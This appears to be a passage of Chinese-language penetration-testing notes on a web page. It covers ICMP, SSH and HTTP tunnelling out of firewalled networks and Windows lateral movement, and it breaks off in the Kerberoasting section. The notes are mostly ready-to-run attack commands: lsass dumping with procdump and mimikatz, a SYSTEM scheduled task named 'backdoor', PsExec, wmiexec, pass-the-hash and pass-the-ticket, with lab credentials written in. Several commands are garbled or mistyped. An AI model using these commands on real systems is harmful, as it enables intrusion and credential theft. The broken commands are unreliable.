+<div class="el-p"><p>后生成反向pyloud</p></div>
+<div class="el-p"><p>上线后输入两个指令</p></div>
+<div class="el-p"><p>checkin与mode dns-txt</p></div>
+<div class="el-h5"><h5 id="防火墙设置出站规则只有icmp转发内网穿透" data-heading="防火墙设置出站规则只有icmp(转发内网穿透)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>防火墙设置出站规则只有icmp(转发内网穿透)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#防火墙设置出站规则只有icmp转发内网穿透" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>使用情况当服务器设置出站规则只有icmp时,且域横向使用</p></div>
+<div class="el-p"><p>这个工具需配合pingtunnel使用</p></div>
+<div class="el-p"><p>先将pingtunnel与iox上传至linux与目标服务器</p></div>
+<div class="el-p"><p>后再linux输入命令</p></div>
+<div class="el-p"><p>接受客户端传递的icmp</p></div>
+<div class="el-p"><p>./pingtunnel -type server</p></div>
+<div class="el-p"><p>将本地4455转至5566端口</p></div>
+<div class="el-p"><p>./iox proxy -l 4455 -l 5566</p></div>
+<div class="el-p"><p>后再目标服务器上输入命令</p></div>
+<div class="el-p"><p>pingtunnel -type client -; 127.0.0.1:2222 -s kali的ip地址 -t<br/>
+kali的ip地址:4455 -tcp l -noprint 1 -nolog 1</p></div>
+<div class="el-p"><p>建立socks节点绑定3389端口</p></div>
+<div class="el-p"><p>iox.exe proxy -r 127.0.0.1:2222</p></div>
+<div class="el-p"><p>最后用proxifier连接</p></div>
+<div class="el-h5"><h5 id="smb上线-开防火墙入站445端口" data-heading="smb上线-开防火墙入站445端口"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>smb上线-开防火墙入站445端口<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#smb上线-开防火墙入站445端口" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>适用场景：防火墙放行的入口打不下利用放行的smb移动获取权限</p></div>
+<div class="el-p"><p>利用条件：密码喷射或已知口令的情况下直接正向smb横向移动拿下</p></div>
+<div class="el-h5"><h5 id="ssh隧道linux" data-heading="ssh隧道（linux）"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>ssh隧道（linux）<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#ssh隧道linux" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>适用场景</p></div>
+<div class="el-p"><p>内网主机防火墙限制了出网协议，但开放了ssh，可以利用ssh转发流量实现内网穿透</p></div>
+<div class="el-p"><p>条件</p></div>
+<div class="el-p"><p>被控主机支持ssh协议（windows需要安装支持软件）</p></div>
+<div class="el-p"><p>将2.22上80端口流量转发到xx.xx上的1234端口</p></div>
+<div class="el-p"><p>ssh -CFNG -R 1234:192.168.2.22:80 &lt;<a href="mailto:root@xx.xx.xx.xx" class="external external-link">root@xx.xx.xx.xx<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a>></p></div>
+<div class="el-h5"><h5 id="http隧道工具" data-heading="http隧道工具"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>http隧道工具<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#http隧道工具" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>应用场景，当目标开启防火墙时，只能解决出站没有限制的情况</p></div>
+<div class="el-p"><p>生成文件，上传到目标服务器</p></div>
+<div class="el-p"><p>python neoreg.py generate -k 密码</p></div>
+<div class="el-p"><p>使用neoreg.py连接web服务器，在本地建立socks5代理</p></div>
+<div class="el-p"><p>python neoreg.py -k 密码 -u http://xx/tunnel.php</p></div>
+<div class="el-h3"><h3 id="横向渗透" data-heading="横向渗透"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>横向渗透<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#横向渗透" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-p"><p>信息收集的下一步，一步步向域控进发</p></div>
+<div class="el-h4"><h4 id="atschtasks" data-heading="At&amp;schtasks"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>At&amp;schtasks<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#atschtasks" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p><strong>流程</strong></p></div>
+<div class="el-p"><p>1 ，建立ipc链接到目标主机</p></div>
+<div class="el-p"><p>2，拷贝要执行的命令到目标主机 或者将msf的木马病毒上传上去</p></div>
+<div class="el-p"><p>3，查看目标时间，创建计划任务（At&amp;schtasks） 定时执行拷贝的脚本</p></div>
+<div class="el-p"><p>4，删除ipc链接</p></div>
+<div class="el-p"><p><strong>建立ipc链接结构</strong></p></div>
+<div class="el-p"><p>前提对方需开启139,445端口, 可以使用sharpscan</p></div>
+<div class="el-p"><p>Net use \xx.xx.xx.xx\ipc$ ”pssword”<br/>
+/user:”username” #工作组</p></div>
+<div class="el-p"><p>Net use \xx.xx.xx.xx\ipc$ ”pssword”<br/>
+/user:domain\username” #域内</p></div>
+<div class="el-p"><p>Dir \xx.xx.xx.xx\c$\ #查看文件列表</p></div>
+<div class="el-p"><p>Copy \xx.xx.xx.xx\c$\1.bat<br/>
+1.bat #下载文件</p></div>
+<div class="el-p"><p>Copy 1.bat \xx.xx.xx.xx\c$ #复制文件</p></div>
+<div class="el-p"><p>Net use \xx.xx.xx.xx\c$\1.bat / del<br/>
+#删除文件</p></div>
+<div class="el-p"><p>net use\xx.xx.xx.xx\ipc$ /delete #删除ipc连接</p></div>
+<div class="el-p"><p>type<br/>
+\192.168.183.130\c$\Users\Administrator\result.txt<br/>
+查看文件</p></div>
+<div class="el-p"><p><strong>批量ipc连接</strong></p></div>
+<div class="el-p"><p>For /F i\ipc$”pssword”<br/>
+/user:domain\username</p></div>
+<div class="el-p"><p>Net user查看ipc连接</p></div>
+<div class="el-p"><p>#批量检测ip对应明文连接</p></div>
+<div class="el-p"><p>或者用python编写脚本，可多个字典进行爆破</p></div>
+<div class="el-p"><p>Pyinstaller -F maka.py #生成可执行exe文件</p></div>
+<div class="el-p"><p><strong>At&amp;lt;windows2012</strong></p></div>
+<div class="el-p"><p>Net use \server\ipc$”pssword”<br/>
+/user:domain\username #建立连接</p></div>
+<div class="el-p"><p>Copy 1.bat \xx.xx.xx.xx\c$ #复制命令文件</p></div>
+<div class="el-p"><p>At \xx.xx.xx.xx 12.00 c:\1.bat #添加任务计划</p></div>
+<div class="el-p"><p>at \192.168.183.130 1 /delete// 1为计划任务的ID #删除计划</p></div>
+<div class="el-p"><p><strong>Schtasks >=windows2012</strong></p></div>
+<div class="el-p"><p>net use \server\ipc$”pssword”<br/>
+/user:domain\username #建立连接</p></div>
+<div class="el-p"><p>copy 1.bat \xx.xx.xx.xx\c$ #复制命令文件</p></div>
+<div class="el-p"><p>schtasks /create /s 192.168.183.130 /tn backdoor /sc minute /mo 1 /tr<br/>
+c:\shell.exe /ru system /f #创建adduser任务对应执行文件</p></div>
+<div class="el-p"><p>schtasks /run /s 192.168.183.130 /i /tn backdoor #运行adduser任务</p></div>
+<div class="el-p"><p>schtasks /delete /s 192.168.183.130 /tn “backdoor” /f #删除任务</p></div>
+<div class="el-h4"><h4 id="procdumpmimicatz获取密码hash值" data-heading="Procdump+mimicatz获取密码hash值"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Procdump+mimicatz获取密码hash值<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#procdumpmimicatz获取密码hash值" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>介绍：由于Procdump是微软的软件，可能不会被杀，但在我测试的时候会被拦截</p></div>
+<div class="el-p"><p>流程：把Procdump上传到目标机器，获取文件lsass.dmp，再把文件放到本地mimikatz去运行。</p></div>
+<div class="el-p"><p>Procdump指令</p></div>
+<div class="el-p"><p>~/Desktop\内网渗透\Procdump\procdump64.exe -accepteula -mm<br/>
+lsass.exe lsass.dmp</p></div>
+<div class="el-p"><p>Mimicatz指令</p></div>
+<div class="el-p"><p>Sekurlsa::minidump lsass.dmp</p></div>
+<div class="el-p"><p>Sekurlsa::logonpasswords full</p></div>
+<div class="el-h4"><h4 id="hashcat" data-heading="Hashcat"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Hashcat<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#hashcat" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>直接通过工具hashcat算出明文密码</p></div>
+<div class="el-p"><p>Hashcat -a 0 -m 1000 hash 字典 -o maka</p></div>
+<div class="el-h4"><h4 id="sc命令" data-heading="sc命令"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>sc命令<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#sc命令" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>介绍</p></div>
+<div class="el-p"><p>建立完ipc连接后可以进行sc来运行木马文件</p></div>
+<div class="el-p"><p>流程</p></div>
+<div class="el-p"><p>sc \[主机名/IP] create [servicename] binpath= “[path]” #创建服务</p></div>
+<div class="el-p"><p>sc \WIN-ENS2VR5TR3N start bindshell #启动服务</p></div>
+<div class="el-p"><p>sc \127.0.0.1 delete maka #删除服务</p></div>
+<div class="el-h4"><h4 id="psexecexe远程命令行工具" data-heading="PsExec.exe远程命令行工具"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>PsExec.exe远程命令行工具<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#psexecexe远程命令行工具" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>psexec的使用前提：</p></div>
+<div class="el-p"><p>对方主机开启了 admin$ 共享，如果关闭了admin$共享，会提示：找不到网络名</p></div>
+<div class="el-p"><p>对方未开启防火墙</p></div>
+<div class="el-p"><p>如果是工作组环境，则必须使用administrator用户连接（因为要在目标主机上面创建并启动服务），使用其他账号(包括管理员组中的非administrator用户)登录都会提示访问拒绝访问。</p></div>
+<div class="el-p"><p>如果是域环境，即可用普通域用户连接也可以用域管理员用户连接。连接普通域主机可以用普通域用户，连接域控只能用域管理员账户。</p></div>
+<div class="el-p"><p>命令</p></div>
+<div class="el-p"><p>PsExec.exe -accepteula \192.168.52.138 -u god\liukaifeng01 -p<br/>
+Liufupeng123 -s cmd.exe #明文连接</p></div>
+<div class="el-h4"><h4 id="自带wmic明文传递无回显" data-heading="自带wmic明文传递，无回显"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>自带wmic明文传递，无回显<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#自带wmic明文传递无回显" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>wmic /node:192.168.3.4 /user:syk12 /password:syk1433223 process call<br/>
+create “cmd.exe /c \ipconfig > c:\maka.txt\“</p></div>
+<div class="el-h4"><h4 id="vbs文件配合自带cscript明文传递有回显" data-heading="vbs文件配合自带cscript明文传递，有回显"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>vbs文件配合自带cscript明文传递，有回显<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#vbs文件配合自带cscript明文传递有回显" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>优点 vbs好免杀</p></div>
+<div class="el-p"><p>cscript //nologo wmiexec.vbs /shell xx.xx.xx.xx 用户名 密码</p></div>
+<div class="el-h4"><h4 id="套件impacket-wmiexec-明文或hash传递有回显exe版本唯一成功复现的" data-heading="套件impacket wmiexec 明文或hash传递，有回显exe版本(唯一成功复现的)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>套件impacket wmiexec 明文或hash传递，有回显exe版本(唯一成功复现的)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#套件impacket-wmiexec-明文或hash传递有回显exe版本唯一成功复现的" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>工作组</p></div>
+<div class="el-p"><p>python<br/>
+~/Desktop\内网渗透\impacket-master\examples\wmiexec.py<br/>
+./syk12:<a href="mailto:syk1433223@192.168.3.4" class="external external-link">syk1433223@192.168.3.4<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a> “ipconfig”</p></div>
+<div class="el-p"><p>python<br/>
+~/Desktop\内网渗透\impacket-master\examples\wmiexec.py<br/>
+-hashes :哈希值./<a href="mailto:syk12@192.168.3.4" class="external external-link">syk12@192.168.3.4<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a> “ipconfig”</p></div>
+<div class="el-p"><p>域环境</p></div>
+<div class="el-p"><p>python<br/>
+~/Desktop\内网渗透\impacket-master\examples\wmiexec.py<br/>
+god/syk12:<a href="mailto:syk1433223@192.168.3.4" class="external external-link">syk1433223@192.168.3.4<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a> “ipconfig”</p></div>
+<div class="el-p"><p>python<br/>
+~/Desktop\内网渗透\impacket-master\examples\wmiexec.py<br/>
+-hashes :哈希值god/<a href="mailto:syk12@192.168.3.4" class="external external-link">syk12@192.168.3.4<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a> “ipconfig”</p></div>
+<div class="el-h4"><h4 id="pthhashmimikath" data-heading="pth&amp;hash&amp;mimikath"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>pth&amp;hash&amp;mimikath<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#pthhashmimikath" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>pth在内网渗透中是一种很经典的攻击方式，原理就是攻击者可以直接通过lm<br/>
+hash和ntml hash 访问远程主机或服务，而不用提供明文密码</p></div>
+<div class="el-p"><p>域环境</p></div>
+<div class="el-p"><p>sekurlsa::pth /user:用户名 /domain:域环境 /ntlm:hash值</p></div>
+<div class="el-p"><p>工作组</p></div>
+<div class="el-p"><p>sekurlsa::pth /user:用户名 /domain:workgroup /ntlm:hash值</p></div>
+<div class="el-h4"><h4 id="ptkkekeo工具" data-heading="ptk&amp;kekeo工具"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>ptk&amp;kekeo工具<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#ptkkekeo工具" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>攻击者获取一个有效的Kerberos票据后，就可以将其传递（“Pass”）到其他计算机上，模拟票据持有者的身份进行访问，而无需知道实际的明文密码</p></div>
+<div class="el-p"><p><strong>kekeo工具</strong></p></div>
+<div class="el-p"><p>kekeo明文<strong>一步完成“请求票据”并“导入当前会话”</strong></p></div>
+<div class="el-p"><p>tgt::ask /user:administrator /domain:test.com /password:P@123456 /ptt</p></div>
+<div class="el-p"><p>kekeo hash<strong>一步完成“请求票据”并“导入当前会话”</strong></p></div>
+<div class="el-p"><p>tgt::ask /user:administrator /domain:test.com /ntlm:哈希值 /ptt</p></div>
+<div class="el-p"><p><strong>本地票据(需管理权限,mimicatz中使用)</strong></p></div>
+<div class="el-p"><p>sekurlsa::tickets /export #生成本地连接过的票据，跟cookie差不多吧</p></div>
+<div class="el-p"><p>kerberos:ppt 票据文件</p></div>
+<div class="el-h4"><h4 id="windos远程连接3389端口" data-heading="windos远程连接3389端口"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>windos远程连接3389端口<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#windos远程连接3389端口" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>感觉很鸡肋，3389默认关闭，需要对方开启，而且还需要图形化界面</p></div>
+<div class="el-p"><p>前提</p></div>
+<div class="el-p"><p>对方开启3389端口，已知对面用户名和账号密码</p></div>
+<div class="el-p"><p>示例</p></div>
+<div class="el-p"><p>打开远程连接，输入ip地址，进行连接，后输入账号和密码即可</p></div>
+<div class="el-h4"><h4 id="域横向spn服务针对域环境" data-heading="域横向spn服务(针对域环境)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>域横向spn服务(针对域环境)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#域横向spn服务针对域环境" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>简单来说，你可以把SPN想象成服务的“身份证”。当客户端（如用户电脑）需要访问某个服务器上的特定服务（如数据库）时，它需要向域控制器（DC）请求一张访问该服务的“票证”（TGS），而请求时必须提供这个服务的“身份证号”——也就是SPN。</p></div>
+<div class="el-p"><p><strong>流程</strong><br/>
+探针-》请求-》导出-》破解（一般到这就可以了，后续可能不会成功，主要是获取密码信息）-》重写</p></div>
+<div class="el-p"><p><strong>探针(常见的端口扫描会遭到拦截如nmap，但是spn探针不会,且不需要权限)</strong></p></div>
+<div class="el-p"><p>setspn -q */*</p></div>
+<div class="el-p"><p>setspn -a */* | findstr “服务”</p></div>
+<div class="el-p"><p><strong>请求</strong></p></div>
+<div class="el-p"><p>shell</p></div>
+<div class="el-p"><p>Add-Type -AssemblyName System.IdentityModel</p></div>
+<div class="el-p"><p>New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken<br/>
+-ArgumentList “xxxx”</p></div>
+<div class="el-p"><p>mimikatz</p></div>
+<div class="el-p"><p>mimikatz.exe “kerberos::ask /target:xxxx”</p></div>
+<div class="el-p"><p>票据指令</p></div>
+<div class="el-p"><p>klist #显示票据</p></div>
+<div class="el-p"><p>klist purge #删除所有票据</p></div>
+<div class="el-p"><p><strong>导出票据（mimicatz）</strong></p></div>
+<div class="el-p"><p>kerberos::list /export</p></div>
+<div class="el-p"><p><strong>破解tgsrepcrack工具使用</strong></p></div>
+<div class="el-p"><p>该工具用来破解kirbi文件当中的密码的</p></div>
+<div class="el-p"><p>格式如下</p></div>
